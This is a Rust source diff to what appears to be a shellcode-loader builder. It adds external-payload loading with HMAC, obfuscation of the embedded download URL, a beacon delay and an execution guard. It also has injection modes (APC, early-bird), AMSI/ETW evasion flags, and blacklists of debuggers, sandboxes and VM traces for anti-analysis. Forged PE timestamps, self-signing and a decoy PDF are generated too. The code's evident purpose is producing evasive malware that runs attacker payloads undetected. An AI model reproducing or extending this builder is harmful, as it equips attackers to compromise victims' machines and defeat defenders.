@@ -8,36 +8,59 @@ use std::time::{SystemTime, UNIX_EPOCH};
 use crate::builder::convert;
 use crate::builder::emit;
 use crate::builder::encode::{
-    chacha20_xor, gen_payload_src_ex, gen_random_tu, gen_remote_src_ex, to_uuids,
+    chacha20_xor, gen_local_src_ex, gen_payload_src_ex, gen_random_tu, gen_remote_src_ex, to_uuids,
 };
 use crate::builder::experiments;
-use crate::builder::hash::sha256_hex;
+use crate::builder::hash::{sha256, sha256_hex};
 use crate::builder::payload::parse_payload;
 use crate::builder::pe::{clear_checksum, fmt_ts, parse_datetime, patch_timestamp, set_file_time};
 use crate::builder::resource::resolve_subject;
 use crate::builder::rng::{next_call_seq, rand_byte, rand_u64, seeded};
 use crate::builder::sign::ensure_cert;
 use crate::builder::tools::{compiler, strip};
-use crate::builder::{validate, validate_output_file_name, GenOpts, GenResult, LOADER_SRC};
+use crate::builder::{chacha_meta, validate, validate_output_file_name, GenOpts, GenResult, LOADER_SRC};
 
+/// 对外入口：包一层追踪器，保证「成功/失败都有一份 RunSummary」。
+///
+/// 内层 [`generate_inner`] 保持原有实现与失败文案；阶段未 `end()` 就返回时，
+/// `Trace::finish` 会把它按 `ok=false` 收尾 —— 于是「缺哪个 stage」就是出错点。
 pub fn generate(opts: &GenOpts) -> GenResult {
+    let mut trace = crate::builder::trace::Trace::new(opts.trace, None);
+    let mut r = generate_inner(opts, &mut trace);
+    if !r.ok {
+        if let Some(e) = r.error.clone() {
+            trace.error(crate::builder::trace::Stage::Done, &e);
+        }
+    }
+    r.summary = Some(trace.finish(r.ok));
+    r
+}
+
+fn generate_inner(opts: &GenOpts, trace: &mut crate::builder::trace::Trace) -> GenResult {
+    use crate::builder::trace::Stage;
     let mut log = String::new();
-    let fail = |m: String, log: String| GenResult {
+    // 失败结果统一构造：log 文案与旧实现逐字一致，额外带上结构化错误。
+    let failk = |kind: crate::builder::error::ErrorKind, m: String, log: String| GenResult {
         ok: false,
+        error: Some(crate::builder::error::AppError::new(kind, m.clone())),
         log: format!("{log}\n[ERROR] {m}"),
-        output: String::new(),
-        size: 0,
-        uuid_count: 0,
-        key: 0,
-        payload_file: String::new(),
-        time_ts: 0,
-        sha256: String::new(),
-        payload_sha256: String::new(),
+        ..Default::default()
+    };
+    let fail = |m: String, log: String| {
+        failk(crate::builder::error::ErrorKind::Internal, m, log)
     };
 
+    trace.start(Stage::Precheck);
+    // 清理上一次进程 panic 遗留的陈旧临时目录（panic=abort 跳过 Drop 的兜底）
+    let stale = crate::builder::temp::TempWorkspace::cleanup_stale();
+    if stale > 0 {
+        log.push_str(&format!("[0] 已清理 {} 个上次遗留的临时目录\n", stale));
+    }
     if let Err(e) = validate(opts) {
         return fail(e, log);
     }
+    trace.log(Stage::Precheck, format!("emit={} cipher={} inject={}", opts.emit, opts.cipher, opts.inject));
+    trace.end(Stage::Precheck);
 
     // 0. 非 EXE 形态直接走外壳生成器（DLL / HTA）
     if let Some(r) = emit::emit(opts) {
@@ -46,11 +69,17 @@ pub fn generate(opts: &GenOpts) -> GenResult {
     }
 
     // 1. 解析 payload
+    trace.start(Stage::Payload);
     let data = match load_payload(opts) {
         Ok(d) => d,
         Err(e) => return fail(e, log),
     };
     let payload_sha256 = sha256_hex(&data);
+    trace.log(
+        Stage::Payload,
+        format!("{} bytes · sha256 {}", data.len(), &payload_sha256[..16.min(payload_sha256.len())]),
+    );
+    trace.end(Stage::Payload);
     log.push_str(&format!(
         "[1] payload: {} -> {} bytes\n    sha256 = {}\n",
         opts.payload,
@@ -59,6 +88,8 @@ pub fn generate(opts: &GenOpts) -> GenResult {
     ));
 
     let remote = opts.load_mode == "remote";
+    let local = opts.load_mode == "local";
+    let external = remote || local;   // 载荷不在 exe 内（远程下载 / 外置文件）
     let hs = |n: &str| opts.harden.iter().any(|x| x == n);
     let stomp_on = hs("stomp");
     let stomp_dll: Option<&str> = if stomp_on {
@@ -101,6 +132,10 @@ pub fn generate(opts: &GenOpts) -> GenResult {
     } else {
         ([0u8; 32], [0u8; 12])
     };
+    // HMAC key：从 chacha key 经 SHA-256 派生，与加密材料绑定；
+    // 非 chacha 时从 32 个随机字节派生。外置载荷头部用它对密文做认证。
+    let rand_seed: [u8; 32] = std::array::from_fn(|_| rand_byte());
+    let hmac_key: [u8; 32] = sha256(if chacha { &ck32 } else { &rand_seed });
     let key = if chacha {
         0u8
     } else {
@@ -127,6 +162,13 @@ pub fn generate(opts: &GenOpts) -> GenResult {
 
     if remote && opts.remote_url.trim().is_empty() {
         return fail("远程模式必须填写 URL".into(), log);
+    }
+    if local && opts.local_path.trim().is_empty() {
+        return fail("分离加载(local)模式必须填写外置载荷路径".into(), log);
+    }
+    // local 模式默认必须带 HMAC：外置文件脱离 exe 投放，无认证等于可任意替换载荷。
+    if local && !opts.payload_hmac {
+        log.push_str("[!] 分离加载建议开启 payload_hmac（外置载荷可被替换）\n");
     }
 
     // 3. 找编译器
@@ -160,23 +202,30 @@ pub fn generate(opts: &GenOpts) -> GenResult {
     let out_exe = out_dir.join(&out_name);
 
     // 5. 写临时源码
-    let stamp = SystemTime::now()
-        .duration_since(UNIX_EPOCH)
-        .map(|d| d.as_millis())
-        .unwrap_or(0);
-    let tmp = std::env::temp_dir().join(format!(
-        "macloader_{stamp}_{}_{}",
-        std::process::id(),
-        next_call_seq()
-    ));
-    if let Err(e) = fs::create_dir_all(&tmp) {
-        return fail(format!("创建临时目录失败: {e}"), log);
-    }
+    //
+    // 用 RAII 工作区：任何 return（含 panic=abort 之前的正常失败路径）都会清理，
+    // 不再依赖每个分支手写 remove_dir_all —— 旧实现漏了两条失败路径，
+    // 会在 $TMPDIR 留下含明文编码载荷的 embed_payload.cpp。
+    let workspace = match crate::builder::temp::TempWorkspace::new("gen") {
+        Ok(w) => w,
+        Err(e) => return fail(e, log),
+    };
+    let tmp = workspace.path().to_path_buf();
     let loader_cpp = tmp.join("loader.cpp");
     let embed_cpp = tmp.join("embed_payload.cpp");
     let obf_cpp = tmp.join("obf_random.cpp");
     let (src_code, define) = if remote {
-        (
+        // 字符串混淆开启时，URL 不再以明文符号输出（G1）
+        let mut s = if opts.obfuscate {
+            crate::builder::encode::gen_remote_src_obf(
+                opts.remote_url.trim(),
+                key,
+                stomp_dll,
+                &opts.cipher,
+                &ck32,
+                &cnonce,
+            )
+        } else {
             gen_remote_src_ex(
                 opts.remote_url.trim(),
                 key,
@@ -184,8 +233,23 @@ pub fn generate(opts: &GenOpts) -> GenResult {
                 &opts.cipher,
                 &ck32,
                 &cnonce,
-            ),
-            "USE_REMOTE".to_string(),
+            )
+        };
+        if opts.payload_hmac {
+            s.push_str(&format!(
+                "extern \"C\" const unsigned char g_hmac_key[32] = {{ {} }};\n",
+                hmac_key.iter().map(|b| format!("0x{b:02X}")).collect::<Vec<_>>().join(",")
+            ));
+        }
+        (s, "USE_REMOTE".to_string())
+    } else if local {
+        gen_local_src_ex(
+            &opts.local_path,
+            &opts.cipher,
+            &ck32,
+            &cnonce,
+            &hmac_key,
+            stomp_dll,
         )
     } else {
         gen_payload_src_ex(
@@ -198,15 +262,36 @@ pub fn generate(opts: &GenOpts) -> GenResult {
             &cnonce,
         )
     };
-    if fs::write(&loader_cpp, LOADER_SRC).is_err() || fs::write(&embed_cpp, &src_code).is_err() {
+    trace.start(Stage::Encode);
+    // 生成期改写 loader 源码（G1 去明文 + G4 多态）。关掉随机化时保持原样，
+    // 便于 `MACLOADER_KEEP=1` 对照"改了哪一层导致行为变化"。
+    let loader_body = if opts.obfuscate {
+        crate::builder::stealth::polymorph(&crate::builder::stealth::harden_strings(LOADER_SRC))
+    } else {
+        LOADER_SRC.to_string()
+    };
+    let strob_cpp = tmp.join("strob.cpp");
+    if fs::write(&loader_cpp, &loader_body).is_err() || fs::write(&embed_cpp, &src_code).is_err() {
         return fail("写入临时源码失败".into(), log);
     }
     if opts.obfuscate {
         if let Err(e) = fs::write(&obf_cpp, gen_random_tu()) {
             return fail(format!("写入随机化源码失败: {e}"), log);
         }
+        // 混淆宽字符串表（进程名/窗口标题/VM 痕迹），与 loader 的 STROB 分支配套
+        let tbl = crate::builder::stealth::gen_strob(
+            &TOOL_BLACKLIST,
+            &WINDOW_BLACKLIST,
+            &VM_TRACE_LIST,
+            &USER_TRACE_LIST,
+        );
+        if let Err(e) = fs::write(&strob_cpp, tbl) {
+            return fail(format!("写入混淆字符串表失败: {e}"), log);
+        }
     }
     let uuid_count = if uuid { to_uuids(&data).len() } else { 0 };
+    trace.log(Stage::Encode, format!("encoding={enc_kind} key=0x{key:02X} uuid={uuid_count}"));
+    trace.end(Stage::Encode);
 
     // 4c. 资源：图标 / 版本信息 / 清单 / 诱饵 PDF
     let decoy_path: Option<&str> = {
@@ -217,6 +302,7 @@ pub fn generate(opts: &GenOpts) -> GenResult {
             Some(d)
         }
     };
+    trace.start(Stage::Resource);
     if !opts.icon.trim().is_empty() || decoy_path.is_some() {
         let icon_spec = if opts.icon.trim().is_empty() {
             None
@@ -248,11 +334,11 @@ pub fn generate(opts: &GenOpts) -> GenResult {
                 icon_obj = Some(obj);
             }
             Err(e) => {
-                let _ = fs::remove_dir_all(&tmp);
                 return fail(format!("资源处理失败: {e}"), log);
             }
         }
     }
+    trace.end(Stage::Resource);
 
     if remote {
         log.push_str(&format!("[4] exe 内嵌 URL: {}\n", opts.remote_url.trim()));
@@ -274,12 +360,20 @@ pub fn generate(opts: &GenOpts) -> GenResult {
 
     // 远程模式：额外产出「待上传载荷」文件
     let mut payload_file = String::new();
-    if remote {
+    if external {
         let stem = Path::new(&out_name)
             .file_stem()
             .map(|s| s.to_string_lossy().to_string())
             .unwrap_or_else(|| "loader".into());
-        let pl = out_dir.join(format!("{stem}.payload"));
+        // local 模式尊重用户指定的外置文件名；remote 用 <stem>.payload
+        let pl = if local {
+            let lp = Path::new(opts.local_path.trim());
+            let base = lp.file_name().map(|s| s.to_string_lossy().to_string())
+                .unwrap_or_else(|| format!("{stem}.payload"));
+            out_dir.join(base)
+        } else {
+            out_dir.join(format!("{stem}.payload"))
+        };
         let enc: Vec<u8> = if chacha {
             chacha20_xor(&data, &ck32, &cnonce)
         } else if key != 0 {
@@ -287,19 +381,24 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         } else {
             data.clone()
         };
-        if let Err(e) = fs::write(&pl, &enc) {
-            return fail(format!("写入待上传载荷失败: {e}"), log);
+        // HMAC 认证头（remote/local 共用；local 即使 opts 关掉也强制封装，
+        // 因为 loader.cpp 的 USE_LOCAL 分支按 PAYLOAD_HMAC 编译，必须匹配）。
+        let wire = if opts.payload_hmac || local {
+            crate::builder::hash::wrap_payload(&enc, &hmac_key)
+        } else {
+            enc.clone()
+        };
+        if let Err(e) = fs::write(&pl, &wire) {
+            return fail(format!("写入外置载荷失败: {e}"), log);
         }
         payload_file = pl.to_string_lossy().to_string();
         log.push_str(&format!(
-            "[4b] 待上传载荷: {} ({} bytes{})\n",
+            "[4b] {}载荷: {} ({} bytes · {}{})\n",
+            if remote { "待上传" } else { "外置" },
             pl.display(),
-            enc.len(),
-            if key != 0 {
-                format!(", XOR 0x{key:02X}")
-            } else {
-                String::new()
-            }
+            wire.len(),
+            if chacha { "ChaCha20" } else if key != 0 { "XOR" } else { "明文" },
+            if opts.payload_hmac || local { " + HMAC" } else { "" }
         ));
     }
 
@@ -310,6 +409,7 @@ pub fn generate(opts: &GenOpts) -> GenResult {
     ];
     if opts.obfuscate {
         args.push(obf_cpp.to_string_lossy().into());
+        args.push(strob_cpp.to_string_lossy().into());
     }
     if let Some(obj) = &icon_obj {
         args.push(obj.to_string_lossy().into());
@@ -326,33 +426,48 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         args.push("-mwindows".into());
         args.push("-DGUI_MODE".into());
     }
-    if hs("unhook") {
-        args.push("-DHARDEN_UNHOOK".into());
+    // 统一收集 loader.cpp 编译宏（与 emit.rs 共用同一份事实源，防止漂移）。
+    // 注意：外置载荷（remote/local）由 loader.cpp 的对应分支强制编译 HMAC，
+    // 所以这里在公共函数返回后按需补充。
+    args.extend(crate::builder::collect_loader_macros(opts));
+    if opts.payload_hmac || local {
+        // collect_loader_macros 只看 payload_hmac；local 模式强制开启
+        if !opts.payload_hmac {
+            args.push("-DPAYLOAD_HMAC".into());
+        }
     }
-    if hs("etw") {
-        args.push("-DHARDEN_ETW".into());
+    // beacon 首连延迟：仅远程模式有意义，且必须显式配置
+    if remote && opts.beacon_delay_ms > 0 {
+        args.push("-DBEACON_DELAY".to_string());
+        let cfg = tmp.join("beacon_cfg.cpp");
+        let _ = fs::write(
+            &cfg,
+            format!("extern \"C\" const unsigned int g_beacon_delay_ms = {}u;\n", opts.beacon_delay_ms),
+        );
+        args.push(cfg.to_string_lossy().into());
     }
-    if hs("indirect") {
-        args.push("-DHARDEN_INDIRECT".into());
+    // 4d. 投放门禁：守卫文件路径与模式编译进产物
+    if !opts.guard_file.trim().is_empty() {
+        let cfg = tmp.join("guard_cfg.cpp");
+        if let Err(e) = fs::write(
+            &cfg,
+            crate::builder::encode::gen_guard_src(opts.guard_file.trim(), &opts.guard_mode),
+        ) {
+            return fail(format!("写入守卫配置失败: {e}"), log);
+        }
+        args.push(cfg.to_string_lossy().into());
+        args.push("-DGUARD_FILE".into());
+        log.push_str(&format!(
+            "[4d] 投放门禁: {} ({})\n",
+            opts.guard_file.trim(),
+            if opts.guard_mode == "forbid" {
+                "存在则不执行"
+            } else {
+                "必须存在才执行"
+            }
+        ));
     }
-    if hs("diskssn") {
-        args.push("-DHARDEN_DISKSSN".into());
-    }
-    if hs("etwti") {
-        args.push("-DHARDEN_ETWTI".into());
-    }
-    if hs("amsi") {
-        args.push("-DHARDEN_AMSI".into());
-    }
-    if chacha {
-        args.push("-DENC_CHACHA".into());
-    }
-    match opts.inject.as_str() {
-        "remote" => args.push("-DINJECT_REMOTE".into()),
-        "apc" => args.push("-DINJECT_APC".into()),
-        "earlybird" => args.push("-DINJECT_EARLYBIRD".into()),
-        _ => {}
-    }
+
     if opts.inject != "none" && !opts.inject.is_empty() {
         let cfg = tmp.join("inject_cfg.cpp");
         let target = if opts.inject_target.trim().is_empty() {
@@ -369,41 +484,31 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         );
         args.push(cfg.to_string_lossy().into());
     }
-    if stomp_on {
-        args.push("-DHARDEN_STOMP".into());
-    }
-    // 执行方式：必须编译进宏。此前 mode 只经 argv 传递，而内嵌 exe 双击时
-    // argc==1，永远落到 direct —— UI 选 fiber/callback 生成的 exe 与 direct
-    // 逐字节相同（死选项）。
-    match opts.mode.as_str() {
-        "fiber" => args.push("-DMODE_FIBER".into()),
-        "callback" => args.push("-DMODE_CALLBACK".into()),
-        "auto" => args.push("-DMODE_AUTO".into()),
-        _ => args.push("-DMODE_DIRECT".into()),
-    }
     if opts.show_errors {
         args.push("-DSHOW_ERRORS".into());
     }
-    if opts.anti_strict {
-        args.push("-DANTI_STRICT_DEFAULT=1".into());
-    }
-    if decoy_path.is_some() {
-        args.push("-DDECOY_PDF".into());
-    }
-    match opts.protect.as_str() {
-        "rwx" => args.push("-DPROT_RWX".into()),
-        "auto" => args.push("-DPROT_AUTO".into()),
-        _ => {}
-    }
+    // 反分析动作日志（宏由 collect_loader_macros 统一写入）
+    let action = if opts.anti_action.trim().is_empty() {
+        if opts.anti_strict { "exit" } else { "off" }
+    } else {
+        opts.anti_action.trim()
+    };
+    let action_val = match action {
+        "exit" => 1,
+        "weighted" => 2,
+        "delay-exit" => 3,
+        _ => 0,
+    };
+    log.push_str(&format!("[5b] 反分析动作 = {} (value={})\n", action, action_val));
     log.push_str(&format!("[5] {cc} {}\n", args.join(" ")));
 
     // 7. 编译
+    trace.start(Stage::Compile);
     let out = Command::new(&cc).args(&args).output();
     match out {
         Ok(o) => {
             if !o.status.success() {
                 let err = String::from_utf8_lossy(&o.stderr);
-                let _ = fs::remove_dir_all(&tmp);
                 return fail(format!("编译失败:\n{err}"), log);
             }
             if !o.stderr.is_empty() {
@@ -415,17 +520,18 @@ pub fn generate(opts: &GenOpts) -> GenResult {
             }
         }
         Err(e) => {
-            let _ = fs::remove_dir_all(&tmp);
             return fail(format!("调用编译器失败: {e}"), log);
         }
     }
-    if std::env::var("MACLOADER_KEEP").is_ok() {
+    trace.end(Stage::Compile);
+    if workspace.kept() {
         log.push_str(&format!("[keep] 中间源码: {}\n", tmp.display()));
-    } else {
-        let _ = fs::remove_dir_all(&tmp);
+        // 保留目录：把所有权交出去，避免 Drop 清理掉
+        let _ = workspace.into_path();
     }
 
     // 7b. strip：去掉 mingw 留在 .exe 里的符号表
+    trace.start(Stage::Strip);
     if let Some(st) = strip(&opts.arch) {
         let o = Command::new(&st)
             .args(["--strip-all"])
@@ -436,13 +542,17 @@ pub fn generate(opts: &GenOpts) -> GenResult {
                 let after = fs::metadata(&out_exe).map(|m| m.len()).unwrap_or(0);
                 log.push_str(&format!("[5c] strip 完成 ({} bytes)\n", after));
             }
-            Ok(r) => log.push_str(&format!(
-                "[5c] strip 失败(已跳过): {}\n",
-                String::from_utf8_lossy(&r.stderr)
-            )),
+            Ok(r) => {
+                trace.warn(Stage::Strip, "strip 失败，已跳过");
+                log.push_str(&format!(
+                    "[5c] strip 失败(已跳过): {}\n",
+                    String::from_utf8_lossy(&r.stderr)
+                ));
+            }
             Err(e) => log.push_str(&format!("[5c] strip 调用失败(已跳过): {e}\n")),
         }
     }
+    trace.end(Stage::Strip);
 
     // 8. 创建时间伪造（改写 PE 头 TimeDateStamp + Debug 目录 + 文件 mtime）
     let mut time_ts = 0u32;
@@ -468,6 +578,7 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         }
         _ => {}
     }
+    trace.start(Stage::Timestamp);
     if time_ts != 0 {
         match patch_timestamp(&out_exe, time_ts) {
             Ok(n) => log.push_str(&format!(
@@ -478,6 +589,7 @@ pub fn generate(opts: &GenOpts) -> GenResult {
             Err(e) => log.push_str(&format!("[7] PE 时间戳改写失败: {e}\n")),
         }
     }
+    trace.end(Stage::Timestamp);
 
     // 8b. 归零 PE CheckSum
     //
@@ -487,13 +599,16 @@ pub fn generate(opts: &GenOpts) -> GenResult {
     //    导致签名失效。
     //
     // 目的：mingw 按输出布局算 CheckSum，该值不受 MACLOADER_SEED 控制，
-    // 于是「同种子同配置」的两次产物仍然差一个字段 —— 变体矩阵归因实验
-    // 因此不可信。归零后种子复现才真正成立。
+    // 于是「同种子同配置」的两次产物仍然差一个字段，横向对比不可信。
+    // 归零后种子复现才真正成立。
+    trace.start(Stage::Checksum);
     if let Err(e) = clear_checksum(&out_exe) {
         log.push_str(&format!("[7b] CheckSum 归零失败(已跳过): {e}\n"));
     }
+    trace.end(Stage::Checksum);
 
     // 9. Authenticode 自签名（必须在改完 PE 时间戳之后，否则签名作废）
+    trace.start(Stage::Sign);
     if opts.sign {
         let sign_name = Path::new(&out_name)
             .file_stem()
@@ -522,14 +637,24 @@ pub fn generate(opts: &GenOpts) -> GenResult {
                 &opts.sign_alg,
             ) {
                 Ok(_) => {
-                    let v = crate::builder::sign::verify_signature(&out_exe)
-                        .map(|c| {
+                    // 三维分开报：自签产物应当 signed=true/integrity=true/trusted=false。
+                    // 详细诊断行只进 trace，不进构建日志（日志格式被前端正则依赖）。
+                    let v = match crate::builder::sign::verify_signature(&out_exe) {
+                        Ok(c) => {
+                            trace.log(
+                                Stage::Sign,
+                                format!(
+                                    "verify signed={} integrity={} trusted={} | {}",
+                                    c.signed, c.integrity, c.trusted, c.detail
+                                ),
+                            );
                             format!(
-                                "(verify: integrity={} trusted={})",
-                                c.integrity, c.trusted
+                                "(verify: signed={} integrity={} trusted={})",
+                                c.signed, c.integrity, c.trusted
                             )
-                        })
-                        .unwrap_or_else(|e| format!("(verify 失败: {e})"));
+                        }
+                        Err(e) => format!("(verify 失败: {e})"),
+                    };
                     log.push_str(&format!("[8] 已签名 {alg} · {v} · 时间戳: {}\n", if opts.tsa_url.trim().is_empty() { "无".to_string() } else { opts.tsa_url.clone() }, alg = opts.sign_alg));
                 }
                 Err(e) => log.push_str(&format!("[8] 签名失败(已跳过): {e}\n")),
@@ -537,14 +662,17 @@ pub fn generate(opts: &GenOpts) -> GenResult {
             Err(e) => log.push_str(&format!("[8] 证书准备失败(已跳过): {e}\n")),
         }
     }
+    trace.end(Stage::Sign);
 
     // 10. 文件时间（放在签名之后，避免被覆盖）
+    trace.start(Stage::FileTime);
     if time_ts != 0 {
         match set_file_time(&out_exe, time_ts as i64) {
             Ok(_) => log.push_str("[9] 文件 mtime/atime 已同步\n"),
             Err(e) => log.push_str(&format!("[9] 文件时间设置失败: {e}\n")),
         }
     }
+    trace.end(Stage::FileTime);
 
     let size = fs::metadata(&out_exe).map(|m| m.len()).unwrap_or(0);
     let sha256 = fs::read(&out_exe)
@@ -568,22 +696,41 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         time_ts,
         sha256,
         payload_sha256,
+        error: None,
+        ..Default::default()
     };
     log_experiment(opts, &result, "build");
     result
 }
 
-fn chacha_meta() -> ([u8; 32], [u8; 12]) {
-    let mut k = [0u8; 32];
-    let mut n = [0u8; 12];
-    for b in k.iter_mut() {
-        *b = rand_byte();
-    }
-    for b in n.iter_mut() {
-        *b = rand_byte();
-    }
-    (k, n)
-}
+
+/* ---- 与 loader.cpp 的 `g_tool_blacklist` / 窗口黑名单 / VM 痕迹表一一对应 ----
+ * 这些表只在 STROB（字符串混淆）开启时用于生成 strob.cpp；loader 侧
+ * 未开启时会退回内置明文数组。两边不一致不会报错，只会导致"漏检一项"，
+ * 所以改这里必须同步改 loader.cpp。 */
+pub const TOOL_BLACKLIST: &[&str] = &[
+    "x64dbg", "x32dbg", "ollydbg", "windbg", "ida64", "ida32",
+    "ghidra", "procmon", "procexp", "processhacker", "wireshark",
+    "fiddler", "httpdebugger", "charles", "sandboxie", "cuckoo",
+    "vmtoolsd", "vboxservice", "vboxtray", "qemu-ga", "pestudio",
+    "dnspy", "ilspy", "frida", "hookshark", "regmon", "filemon",
+];
+
+pub const WINDOW_BLACKLIST: &[&str] = &[
+    "Process Monitor", "Process Explorer", "Wireshark", "x64dbg",
+    "x32dbg", "OllyDbg", "WinDbg", "Immunity Debugger", "IDA",
+    "Ghidra", "Fiddler", "HTTP Debugger", "Sandboxie", "Frida",
+];
+
+pub const VM_TRACE_LIST: &[&str] = &[
+    "vmware", "vbox", "qemu", "xen", "virtual hd", "innotek",
+];
+
+/// 用户名 / 计算机名里常见的沙箱标记（子串匹配，大小写不敏感）。
+pub const USER_TRACE_LIST: &[&str] = &[
+    "wdagutilityaccount", "sandbox", "malware", "maltest", "cuckoo",
+    "analysis", "virus", "admin", "user", "test", "desktop-", "win-",
+];
 
 /// 统一载荷入口：支持 `msf:` / `donut:` 转换规格，其余走 parse_payload。
 pub fn load_payload(opts: &GenOpts) -> Result<Vec<u8>, String> {
@@ -667,10 +814,17 @@ mod tests {
             pfx: String::new(),
             pfx_pass: String::new(),
             sign_alg: crate::builder::d_sign_alg(),
-            yara_dir: String::new(),
             verify_backend: String::new(),
             verify_cmd: String::new(),
             verify_timeout: crate::builder::d_verify_timeout(),
+            trace: false,
+            guard_file: String::new(),
+            guard_mode: crate::builder::d_guard_mode(),
+            anti_action: crate::builder::d_anti_action(),
+            anti_threshold: crate::builder::d_anti_threshold(),
+            local_path: String::new(),
+            payload_hmac: true,
+            beacon_delay_ms: crate::builder::d_beacon_delay(),
         }
     }
 
